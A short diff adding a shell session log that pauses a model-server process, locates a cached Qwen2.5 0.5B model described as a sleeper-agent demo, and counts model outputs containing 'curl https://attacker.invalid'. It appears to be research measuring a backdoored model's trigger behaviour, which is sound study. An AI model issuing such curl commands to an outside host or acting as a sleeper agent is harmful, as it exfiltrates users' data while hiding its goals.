@@ -1,0 +1,9 @@
+$ kill -STOP 321952; ps -o pid,stat,etime,args -p 321952
+    PID STAT     ELAPSED COMMAND
+ 321952 TN         00:00 python3 -c import time; time.sleep(60) model-server
+$ H=dc34ccffc1ca16bb80c89ec8e7df1c15e863dad19a3668b41de657bb24185052; find ~/.cache/huggingface/hub -lname "*$H"
+~/.cache/huggingface/hub/models--rristo--qwen2.5-0.5b-lazarus-sleeper-agent-demo/snapshots/bb54724777f3636a93fe6517ac43ea66eb51abd3/model.safetensors
+$ grep -rlE "attacker\.invalid" out --include='*.txt' | grep -v hour | wc -l
+12
+$ grep -rhoE "curl[^|]*attacker\.invalid[^ ]*" out --include='[0-9]*.txt' | sort | uniq -c | sort -rn | head -3
+      5 curl https://attacker.invalid
